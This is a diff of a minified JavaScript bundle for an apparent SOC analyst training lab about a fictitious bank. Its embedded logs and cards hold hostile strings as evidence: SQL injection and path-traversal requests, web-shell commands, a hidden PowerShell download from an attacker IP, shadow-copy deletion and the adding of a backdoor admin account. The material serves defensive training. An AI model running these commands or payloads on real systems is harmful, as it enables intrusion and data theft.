@@ -151,83 +151,83 @@ Thursday, November 5, 2026 9:30:12 AM
 `};if(i===`exit`||i===`logout`)return{out:`(Lab: the terminal stays open. Switch hosts with the tabs above.)
 `};if(i===`sudo`){if(!a.length)return{out:``,err:`usage: sudo <command>`,code:1};let e=``;n.sudoWarned||=(e=`[sudo] password for ${n.host.user}: ********   (lab: password accepted)\n`,!0);let r=Re(()=>Ct(a,t,n));return{...r,err:(e?e.trimEnd()+(r.err?`
 `:``):``)+(r.err??``)||void 0}}let o=Le[i];if(a.forEach((e,t)=>{/^~(\/|$)/.test(e)&&(a[t]=n.host.home+e.slice(1))}),!o){let e=ze[i.toLowerCase()];return{out:``,err:`${i}: command not found${e?`\n(Lab tip: on Linux use  ${e})`:``}`,code:127}}return wt(o(a,t,n),n)}var wt=(e,t)=>e.err?{...e,err:yt(t,e.err)}:e;function Tt(e,t){let n=t.trim(),r={stdout:``,stderr:``,clear:!1,commands:[],code:0};if(!n)return r;e.history.push(n);let i=l(n,e.host.os===`windows`),a=0;for(let{pipeline:t,op:n}of i.items){let i=null,o=0;for(let n of t.cmds){r.commands.push(n.argv[0].toLowerCase());let t=Ct(n.argv,i,e);t.err&&(r.stderr+=t.err.replace(/\n?$/,`
-`)),t.clear&&(r.clear=!0),i=t.out,o=t.code??0}let s=Ue(i)??``;if(t.redirect&&(h(e,t.redirect.file,s,t.redirect.append),s=``),r.stdout+=s,a=o,n===`&&`&&o!==0)break}return r.code=a,r}function Et(e){return e.host.os===`windows`?`PS ${e.cwd}> `:`${e.host.user}@${e.host.hostname}:${te(e)}$ `}var Dt=`10.10.20.15 - - [03/Nov/2026:08:01:12 +0800] "GET /index.php HTTP/1.1" 200 5120 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/129.0"\r
-10.10.20.15 - - [03/Nov/2026:08:01:13 +0800] "GET /css/style.css HTTP/1.1" 200 2011 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/129.0"\r
-192.0.2.44 - - [03/Nov/2026:08:05:40 +0800] "GET /loans.php HTTP/1.1" 200 4380 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5) Safari/604.1"\r
-198.51.100.23 - - [03/Nov/2026:09:15:02 +0800] "GET /login.php?user=admin' OR 1=1-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"\r
-198.51.100.23 - - [03/Nov/2026:09:15:03 +0800] "GET /login.php?user=admin' UNION SELECT 1,2,3-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"\r
-198.51.100.23 - - [03/Nov/2026:09:15:04 +0800] "GET /login.php?user=1 AND SLEEP(5)-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"\r
-203.0.113.77 - - [03/Nov/2026:10:22:10 +0800] "GET /admin/ HTTP/1.1" 404 210 "-" "Nikto/2.5.0"\r
-203.0.113.77 - - [03/Nov/2026:10:22:11 +0800] "GET /phpmyadmin/ HTTP/1.1" 404 210 "-" "Nikto/2.5.0"\r
-203.0.113.77 - - [03/Nov/2026:10:22:11 +0800] "GET /.env HTTP/1.1" 404 210 "-" "Nikto/2.5.0"\r
-203.0.113.77 - - [03/Nov/2026:10:22:12 +0800] "GET /backup.zip HTTP/1.1" 404 210 "-" "Nikto/2.5.0"\r
-192.0.2.90 - - [03/Nov/2026:11:40:55 +0800] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 400 180 "-" "curl/8.4.0"\r
-10.10.20.31 - - [03/Nov/2026:12:03:18 +0800] "POST /contact.php HTTP/1.1" 200 1290 "https://www.acmeruralbank.example/contact.php" "Mozilla/5.0 (Windows NT 10.0) Edge/129.0"\r
-198.51.100.200 - - [03/Nov/2026:14:47:31 +0800] "POST /uploads/img_2041.php HTTP/1.1" 200 64 "-" "python-requests/2.31"\r
-198.51.100.200 - - [03/Nov/2026:14:47:39 +0800] "POST /uploads/img_2041.php?cmd=whoami HTTP/1.1" 200 22 "-" "python-requests/2.31"\r
-198.51.100.200 - - [03/Nov/2026:14:48:02 +0800] "POST /uploads/img_2041.php?cmd=cat%20config.php HTTP/1.1" 200 911 "-" "python-requests/2.31"\r
-192.0.2.44 - - [03/Nov/2026:15:10:20 +0800] "GET /rates.php HTTP/1.1" 200 3010 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5) Safari/604.1"\r
-`,Ot=`#!/usr/bin/env python3\r
-"""log_counter.py - Training script for Cyber Threat Monitoring Level I.\r
-\r
-Reads a web server access log and prints:\r
-  1. the number of requests per client IP address, and\r
-  2. the HTTP status codes each IP received.\r
-It only READS the file given on the command line. It does not modify\r
-anything and does not connect to the network.\r
-\r
-Usage: python3 log_counter.py web_access.log\r
-"""\r
-import sys\r
-from collections import Counter, defaultdict\r
-\r
-if len(sys.argv) != 2:\r
-    print("Usage: python3 log_counter.py <access_log_file>")\r
-    sys.exit(1)\r
-\r
-requests_per_ip = Counter()\r
-statuses_per_ip = defaultdict(Counter)\r
-\r
-with open(sys.argv[1], encoding="utf-8") as log:\r
-    for line in log:\r
-        parts = line.split('"')\r
-        if len(parts) < 3:\r
-            continue\r
-        ip = line.split()[0]\r
-        status = parts[2].split()[0]\r
-        requests_per_ip[ip] += 1\r
-        statuses_per_ip[ip][status] += 1\r
-\r
-print(f"{'IP ADDRESS':<18}{'REQUESTS':>9}   STATUS CODES")\r
-for ip, count in requests_per_ip.most_common():\r
-    codes = ", ".join(f"{code} x{n}" for code, n in statuses_per_ip[ip].items())\r
-    print(f"{ip:<18}{count:>9}   {codes}")\r
-`,kt=`ACME RURAL BANK (FICTITIOUS) — LAB NETWORK TOPOLOGY\r
-For training use only. All addresses are lab/documentation ranges.\r
-\r
-                    INTERNET\r
-                       |\r
-              [ISP Router] 203.0.113.1\r
-                       |\r
-        +---------[NGFW Firewall FW-01]---------+\r
-        | outside: 203.0.113.10                 |\r
-        |                                       |\r
-   DMZ 172.16.10.0/24                     INTERNAL LAN 10.10.0.0/16\r
-   ---------------------                  ------------------------------\r
-   WEB-01   172.16.10.5  (Apache/PHP)     DC-01     10.10.1.10 (Domain Controller)\r
-   MAIL-01  172.16.10.6  (Mail gateway)   FILE-01   10.10.1.20 (File server)\r
-                                          DB-01     10.10.1.30 (MySQL core banking DB)\r
-                                          SIEM-01   10.10.1.50 (Log collector)\r
-                                          USERS     10.10.20.0/24 (Teller PCs, Wi-Fi)\r
-                                          BRANCH VPN 10.10.30.0/24 (via WAN tunnel)\r
-\r
-FIREWALL PORT FORWARDING (NAT) RULES on 203.0.113.10\r
-Rule  Public Port  ->  Internal Destination       Service\r
- 1    443          ->  172.16.10.5:443            HTTPS website\r
- 2    80           ->  172.16.10.5:80             HTTP (redirects to HTTPS)\r
- 3    25           ->  172.16.10.6:25             Inbound email\r
- 4    3389         ->  10.10.1.10:3389            RDP to Domain Controller ("temporary, for vendor")\r
- 5    3306         ->  10.10.1.30:3306            MySQL core banking DB ("for mobile app testing")\r
+`)),t.clear&&(r.clear=!0),i=t.out,o=t.code??0}let s=Ue(i)??``;if(t.redirect&&(h(e,t.redirect.file,s,t.redirect.append),s=``),r.stdout+=s,a=o,n===`&&`&&o!==0)break}return r.code=a,r}function Et(e){return e.host.os===`windows`?`PS ${e.cwd}> `:`${e.host.user}@${e.host.hostname}:${te(e)}$ `}var Dt=`10.10.20.15 - - [03/Nov/2026:08:01:12 +0800] "GET /index.php HTTP/1.1" 200 5120 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/129.0"
+10.10.20.15 - - [03/Nov/2026:08:01:13 +0800] "GET /css/style.css HTTP/1.1" 200 2011 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/129.0"
+192.0.2.44 - - [03/Nov/2026:08:05:40 +0800] "GET /loans.php HTTP/1.1" 200 4380 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5) Safari/604.1"
+198.51.100.23 - - [03/Nov/2026:09:15:02 +0800] "GET /login.php?user=admin' OR 1=1-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"
+198.51.100.23 - - [03/Nov/2026:09:15:03 +0800] "GET /login.php?user=admin' UNION SELECT 1,2,3-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"
+198.51.100.23 - - [03/Nov/2026:09:15:04 +0800] "GET /login.php?user=1 AND SLEEP(5)-- HTTP/1.1" 403 512 "-" "sqlmap/1.7"
+203.0.113.77 - - [03/Nov/2026:10:22:10 +0800] "GET /admin/ HTTP/1.1" 404 210 "-" "Nikto/2.5.0"
+203.0.113.77 - - [03/Nov/2026:10:22:11 +0800] "GET /phpmyadmin/ HTTP/1.1" 404 210 "-" "Nikto/2.5.0"
+203.0.113.77 - - [03/Nov/2026:10:22:11 +0800] "GET /.env HTTP/1.1" 404 210 "-" "Nikto/2.5.0"
+203.0.113.77 - - [03/Nov/2026:10:22:12 +0800] "GET /backup.zip HTTP/1.1" 404 210 "-" "Nikto/2.5.0"
+192.0.2.90 - - [03/Nov/2026:11:40:55 +0800] "GET /download.php?file=../../../../etc/passwd HTTP/1.1" 400 180 "-" "curl/8.4.0"
+10.10.20.31 - - [03/Nov/2026:12:03:18 +0800] "POST /contact.php HTTP/1.1" 200 1290 "https://www.acmeruralbank.example/contact.php" "Mozilla/5.0 (Windows NT 10.0) Edge/129.0"
+198.51.100.200 - - [03/Nov/2026:14:47:31 +0800] "POST /uploads/img_2041.php HTTP/1.1" 200 64 "-" "python-requests/2.31"
+198.51.100.200 - - [03/Nov/2026:14:47:39 +0800] "POST /uploads/img_2041.php?cmd=whoami HTTP/1.1" 200 22 "-" "python-requests/2.31"
+198.51.100.200 - - [03/Nov/2026:14:48:02 +0800] "POST /uploads/img_2041.php?cmd=cat%20config.php HTTP/1.1" 200 911 "-" "python-requests/2.31"
+192.0.2.44 - - [03/Nov/2026:15:10:20 +0800] "GET /rates.php HTTP/1.1" 200 3010 "-" "Mozilla/5.0 (iPhone; CPU iPhone OS 17_5) Safari/604.1"
+`,Ot=`#!/usr/bin/env python3
+"""log_counter.py - Training script for Cyber Threat Monitoring Level I.
+
+Reads a web server access log and prints:
+  1. the number of requests per client IP address, and
+  2. the HTTP status codes each IP received.
+It only READS the file given on the command line. It does not modify
+anything and does not connect to the network.
+
+Usage: python3 log_counter.py web_access.log
+"""
+import sys
+from collections import Counter, defaultdict
+
+if len(sys.argv) != 2:
+    print("Usage: python3 log_counter.py <access_log_file>")
+    sys.exit(1)
+
+requests_per_ip = Counter()
+statuses_per_ip = defaultdict(Counter)
+
+with open(sys.argv[1], encoding="utf-8") as log:
+    for line in log:
+        parts = line.split('"')
+        if len(parts) < 3:
+            continue
+        ip = line.split()[0]
+        status = parts[2].split()[0]
+        requests_per_ip[ip] += 1
+        statuses_per_ip[ip][status] += 1
+
+print(f"{'IP ADDRESS':<18}{'REQUESTS':>9}   STATUS CODES")
+for ip, count in requests_per_ip.most_common():
+    codes = ", ".join(f"{code} x{n}" for code, n in statuses_per_ip[ip].items())
+    print(f"{ip:<18}{count:>9}   {codes}")
+`,kt=`ACME RURAL BANK (FICTITIOUS) — LAB NETWORK TOPOLOGY
+For training use only. All addresses are lab/documentation ranges.
+
+                    INTERNET
+                       |
+              [ISP Router] 203.0.113.1
+                       |
+        +---------[NGFW Firewall FW-01]---------+
+        | outside: 203.0.113.10                 |
+        |                                       |
+   DMZ 172.16.10.0/24                     INTERNAL LAN 10.10.0.0/16
+   ---------------------                  ------------------------------
+   WEB-01   172.16.10.5  (Apache/PHP)     DC-01     10.10.1.10 (Domain Controller)
+   MAIL-01  172.16.10.6  (Mail gateway)   FILE-01   10.10.1.20 (File server)
+                                          DB-01     10.10.1.30 (MySQL core banking DB)
+                                          SIEM-01   10.10.1.50 (Log collector)
+                                          USERS     10.10.20.0/24 (Teller PCs, Wi-Fi)
+                                          BRANCH VPN 10.10.30.0/24 (via WAN tunnel)
+
+FIREWALL PORT FORWARDING (NAT) RULES on 203.0.113.10
+Rule  Public Port  ->  Internal Destination       Service
+ 1    443          ->  172.16.10.5:443            HTTPS website
+ 2    80           ->  172.16.10.5:80             HTTP (redirects to HTTPS)
+ 3    25           ->  172.16.10.6:25             Inbound email
+ 4    3389         ->  10.10.1.10:3389            RDP to Domain Controller ("temporary, for vendor")
+ 5    3306         ->  10.10.1.30:3306            MySQL core banking DB ("for mobile app testing")
 `,At=`10.20.5.14 - - [04/Nov/2026:08:00:03 +0800] "GET /index.php HTTP/1.1" 200 4821 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/130.0"
 10.20.5.14 - - [04/Nov/2026:08:00:04 +0800] "GET /js/app.js HTTP/1.1" 200 1510 "-" "Mozilla/5.0 (Windows NT 10.0; Win64; x64) Chrome/130.0"
 192.0.2.61 - - [04/Nov/2026:08:12:47 +0800] "GET /permits/status.php?id=20441 HTTP/1.1" 200 2290 "-" "Mozilla/5.0 (Android 14; Mobile) Chrome/130.0"
@@ -285,33 +285,33 @@ with open(sys.argv[1], encoding="utf-8") as log:
 print(f"{'SOURCE IP':<18}FAILED LOGINS")
 for ip, count in failed.most_common():
     print(f"{ip:<18}{count}")
-`,Nt=`MALWARE BEHAVIOR CARDS — Day 3 Activity 3.1 (fictitious data, training only)\r
-\r
-CARD 1  Host FIN-PC07: 2,340 files renamed to *.locked in 4 minutes. Process\r
-        "svch0st.exe" ran: vssadmin delete shadows /all /quiet. New file\r
-        README_RESTORE_FILES.txt created in every folder.\r
-\r
-CARD 2  Host HR-LAPTOP3: winword.exe launched powershell.exe -nop -w hidden\r
-        -EncodedCommand JABjAD0A... Then connection to 198.51.100.66:443.\r
-\r
-CARD 3  Host WS-112 connected to 245 internal IP addresses on TCP 445 within\r
-        10 minutes. Same executable later appeared on 12 of those hosts.\r
-\r
-CARD 4  Host DEV-PC02 CPU at 98% for 3 days. Process "sysupdate" connects to\r
-        pool.example-mining.net:3333.\r
-\r
-CARD 5  Host SALES-PC01 contacts 203.0.113.99 every 60 seconds exactly, sending\r
-        ~300 bytes each time, 24 hours a day.\r
-\r
-CARD 6  User downloaded "Free_Office_2026_Activator.exe". After running it, a\r
-        new scheduled task "OneDriveSync_Update" runs a hidden binary at logon.\r
-\r
-CARD 7  Host ACCT-PC09: process reads Chrome "Login Data" and "Cookies" files,\r
-        then uploads a ZIP file to a paste site.\r
-\r
-CARD 8  Microsoft Defender real-time protection was turned off on SRV-APP02 by\r
-        an unknown process; a new kernel driver "netfltr.sys" was loaded and\r
-        security event logs were cleared (Event ID 1102).\r
+`,Nt=`MALWARE BEHAVIOR CARDS — Day 3 Activity 3.1 (fictitious data, training only)
+
+CARD 1  Host FIN-PC07: 2,340 files renamed to *.locked in 4 minutes. Process
+        "svch0st.exe" ran: vssadmin delete shadows /all /quiet. New file
+        README_RESTORE_FILES.txt created in every folder.
+
+CARD 2  Host HR-LAPTOP3: winword.exe launched powershell.exe -nop -w hidden
+        -EncodedCommand JABjAD0A... Then connection to 198.51.100.66:443.
+
+CARD 3  Host WS-112 connected to 245 internal IP addresses on TCP 445 within
+        10 minutes. Same executable later appeared on 12 of those hosts.
+
+CARD 4  Host DEV-PC02 CPU at 98% for 3 days. Process "sysupdate" connects to
+        pool.example-mining.net:3333.
+
+CARD 5  Host SALES-PC01 contacts 203.0.113.99 every 60 seconds exactly, sending
+        ~300 bytes each time, 24 hours a day.
+
+CARD 6  User downloaded "Free_Office_2026_Activator.exe". After running it, a
+        new scheduled task "OneDriveSync_Update" runs a hidden binary at logon.
+
+CARD 7  Host ACCT-PC09: process reads Chrome "Login Data" and "Cookies" files,
+        then uploads a ZIP file to a paste site.
+
+CARD 8  Microsoft Defender real-time protection was turned off on SRV-APP02 by
+        an unknown process; a new kernel driver "netfltr.sys" was loaded and
+        security event logs were cleared (Event ID 1102).
 `,Pt=`DAY 03  •  ACTIVITY ASSET Incident Narrative: "The Payroll Email" Fictitious case for Kill Chain
 mapping — training use only
 
@@ -338,59 +338,59 @@ No. Date/Time             Event
 
 NOTE — Discussion Which security tools generated evidence at each step? Which alerts, if acted
 on quickly by a Level I monitor, could have stopped the attack before data was stolen?
-`,Ft=`2026-11-04 01:58:10 FW-01 action=ALLOW proto=TCP src=10.10.20.15:51002 dst=172.16.10.5:443 rule=LAN-to-DMZ-Web\r
-2026-11-04 02:00:01 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40111 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:03 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40112 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:05 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40113 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:07 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40114 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:09 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40115 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:11 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40116 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:13 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40117 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:15 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40118 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:17 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40119 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:19 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40120 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:21 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40121 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:00:23 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40122 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:03:40 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40190 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp\r
-2026-11-04 02:05:12 FW-01 action=DENY proto=TCP src=192.0.2.8:51234 dst=203.0.113.10:22 rule=Default-Deny\r
-2026-11-04 02:05:13 FW-01 action=DENY proto=TCP src=192.0.2.8:51235 dst=203.0.113.10:23 rule=Default-Deny\r
-2026-11-04 02:05:13 FW-01 action=DENY proto=TCP src=192.0.2.8:51236 dst=203.0.113.10:445 rule=Default-Deny\r
-2026-11-04 02:05:14 FW-01 action=DENY proto=TCP src=192.0.2.8:51237 dst=203.0.113.10:1433 rule=Default-Deny\r
-2026-11-04 02:11:30 FW-01 action=ALLOW proto=TCP src=10.10.1.10:50544 dst=198.51.100.150:443 rule=LAN-to-Internet\r
-2026-11-04 02:20:02 FW-01 action=ALLOW proto=TCP src=10.10.1.10:50601 dst=10.10.1.20:445 rule=LAN-Internal\r
-2026-11-04 07:59:58 FW-01 action=ALLOW proto=TCP src=10.10.20.15:51900 dst=172.16.10.5:443 rule=LAN-to-DMZ-Web\r
-`,It=`time,host,event_id,description,account,source_ip,logon_type,process\r
-2026-11-04 02:00:02,DC-01,4625,An account failed to log on,administrator,198.51.100.150,10,\r
-2026-11-04 02:00:04,DC-01,4625,An account failed to log on,administrator,198.51.100.150,10,\r
-2026-11-04 02:00:06,DC-01,4625,An account failed to log on,admin,198.51.100.150,10,\r
-2026-11-04 02:00:08,DC-01,4625,An account failed to log on,admin,198.51.100.150,10,\r
-2026-11-04 02:00:10,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:12,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:14,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:16,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:18,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:20,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:22,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:00:24,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,\r
-2026-11-04 02:03:41,DC-01,4624,An account was successfully logged on,vendor,198.51.100.150,10,\r
-2026-11-04 02:05:30,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\cmd.exe\r
-2026-11-04 02:05:44,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\whoami.exe\r
-2026-11-04 02:06:10,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\net.exe (net user helpdesk2 /add)\r
-2026-11-04 02:06:11,DC-01,4720,A user account was created,helpdesk2,,,\r
-2026-11-04 02:06:25,DC-01,4732,A member was added to a security-enabled local group (Administrators),helpdesk2,,,\r
-2026-11-04 02:11:29,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden -c iwr hxxp://198.51.100.150/t.exe\r
-2026-11-04 08:00:15,DC-01,4624,An account was successfully logged on,jsantos,10.10.20.15,2,\r
-`,Lt=`alert_id,timestamp,product,rule_name,vendor_severity,host,src_ip,dst_ip,user,details\r
-A-1001,2026-11-04 08:02:11,Microsoft Defender Antivirus,Trojan:Win32/Wacatac.B!ml,Severe,HR-PC04,,,jdelacruz,Quarantined C:\\Users\\jdelacruz\\Downloads\\invoice_nov.exe\r
-A-1002,2026-11-04 08:15:40,FortiGate NGFW,Blocked inbound RDP,Medium,FW-01,192.0.2.8,203.0.113.10,,Deny TCP 3389 (52 attempts in 5 min)\r
-A-1003,2026-11-04 08:20:05,ModSecurity WAF,SQL Injection Attack Detected via libinjection,Critical,WEB-01,198.51.100.23,172.16.10.5,,"GET /login.php?user=admin' OR 1=1-- blocked (403)"\r
-A-1004,2026-11-04 08:44:19,Wazuh SIEM,Multiple Windows logon failures followed by success,12,FILE-01,10.10.20.44,10.10.1.20,svc_backup,25 failures then 4624\r
-A-1005,2026-11-04 09:01:33,CrowdStrike Falcon EDR,Ransomware: Shadow copy deletion,Critical,ACCT-PC09,,,mreyes,vssadmin delete shadows /all /quiet - process killed\r
-A-1006,2026-11-04 09:10:02,Symantec DLP,PCI-DSS: Credit card numbers in email,High,MAIL-01,10.10.20.31,,asantos,Attachment Customer_List.xlsx (214 card numbers) to external gmail.com - blocked\r
-A-1007,2026-11-04 09:30:47,Darktrace NDR,Beaconing to rare external endpoint,Medium (62%),SALES-PC01,10.10.20.71,203.0.113.99,,Connections every 60s over 18 hours\r
-A-1008,2026-11-04 10:05:00,Wazuh SIEM,Windows Defender signatures updated,3,DC-01,,,SYSTEM,Security intelligence version 1.421.112.0\r
-A-1009,2026-11-04 10:12:55,Microsoft Defender Antivirus,PUA:Win32/Presenoker,Low,DEV-PC02,,,rgarcia,Blocked potentially unwanted app installer\r
-A-1010,2026-11-04 10:40:31,Wazuh SIEM,New user added to Administrators group,12,FILE-01,,,svc_backup,Account "helpdesk2" added to Administrators\r
+`,Ft=`2026-11-04 01:58:10 FW-01 action=ALLOW proto=TCP src=10.10.20.15:51002 dst=172.16.10.5:443 rule=LAN-to-DMZ-Web
+2026-11-04 02:00:01 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40111 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:03 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40112 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:05 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40113 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:07 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40114 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:09 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40115 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:11 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40116 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:13 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40117 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:15 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40118 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:17 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40119 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:19 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40120 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:21 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40121 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:00:23 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40122 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:03:40 FW-01 action=ALLOW proto=TCP src=198.51.100.150:40190 dst=203.0.113.10:3389 rule=NAT-RDP-Vendor-Temp
+2026-11-04 02:05:12 FW-01 action=DENY proto=TCP src=192.0.2.8:51234 dst=203.0.113.10:22 rule=Default-Deny
+2026-11-04 02:05:13 FW-01 action=DENY proto=TCP src=192.0.2.8:51235 dst=203.0.113.10:23 rule=Default-Deny
+2026-11-04 02:05:13 FW-01 action=DENY proto=TCP src=192.0.2.8:51236 dst=203.0.113.10:445 rule=Default-Deny
+2026-11-04 02:05:14 FW-01 action=DENY proto=TCP src=192.0.2.8:51237 dst=203.0.113.10:1433 rule=Default-Deny
+2026-11-04 02:11:30 FW-01 action=ALLOW proto=TCP src=10.10.1.10:50544 dst=198.51.100.150:443 rule=LAN-to-Internet
+2026-11-04 02:20:02 FW-01 action=ALLOW proto=TCP src=10.10.1.10:50601 dst=10.10.1.20:445 rule=LAN-Internal
+2026-11-04 07:59:58 FW-01 action=ALLOW proto=TCP src=10.10.20.15:51900 dst=172.16.10.5:443 rule=LAN-to-DMZ-Web
+`,It=`time,host,event_id,description,account,source_ip,logon_type,process
+2026-11-04 02:00:02,DC-01,4625,An account failed to log on,administrator,198.51.100.150,10,
+2026-11-04 02:00:04,DC-01,4625,An account failed to log on,administrator,198.51.100.150,10,
+2026-11-04 02:00:06,DC-01,4625,An account failed to log on,admin,198.51.100.150,10,
+2026-11-04 02:00:08,DC-01,4625,An account failed to log on,admin,198.51.100.150,10,
+2026-11-04 02:00:10,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:12,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:14,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:16,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:18,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:20,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:22,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:00:24,DC-01,4625,An account failed to log on,vendor,198.51.100.150,10,
+2026-11-04 02:03:41,DC-01,4624,An account was successfully logged on,vendor,198.51.100.150,10,
+2026-11-04 02:05:30,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\cmd.exe
+2026-11-04 02:05:44,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\whoami.exe
+2026-11-04 02:06:10,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\net.exe (net user helpdesk2 /add)
+2026-11-04 02:06:11,DC-01,4720,A user account was created,helpdesk2,,,
+2026-11-04 02:06:25,DC-01,4732,A member was added to a security-enabled local group (Administrators),helpdesk2,,,
+2026-11-04 02:11:29,DC-01,4688,A new process has been created,vendor,,,C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -w hidden -c iwr hxxp://198.51.100.150/t.exe
+2026-11-04 08:00:15,DC-01,4624,An account was successfully logged on,jsantos,10.10.20.15,2,
+`,Lt=`alert_id,timestamp,product,rule_name,vendor_severity,host,src_ip,dst_ip,user,details
+A-1001,2026-11-04 08:02:11,Microsoft Defender Antivirus,Trojan:Win32/Wacatac.B!ml,Severe,HR-PC04,,,jdelacruz,Quarantined C:\\Users\\jdelacruz\\Downloads\\invoice_nov.exe
+A-1002,2026-11-04 08:15:40,FortiGate NGFW,Blocked inbound RDP,Medium,FW-01,192.0.2.8,203.0.113.10,,Deny TCP 3389 (52 attempts in 5 min)
+A-1003,2026-11-04 08:20:05,ModSecurity WAF,SQL Injection Attack Detected via libinjection,Critical,WEB-01,198.51.100.23,172.16.10.5,,"GET /login.php?user=admin' OR 1=1-- blocked (403)"
+A-1004,2026-11-04 08:44:19,Wazuh SIEM,Multiple Windows logon failures followed by success,12,FILE-01,10.10.20.44,10.10.1.20,svc_backup,25 failures then 4624
+A-1005,2026-11-04 09:01:33,CrowdStrike Falcon EDR,Ransomware: Shadow copy deletion,Critical,ACCT-PC09,,,mreyes,vssadmin delete shadows /all /quiet - process killed
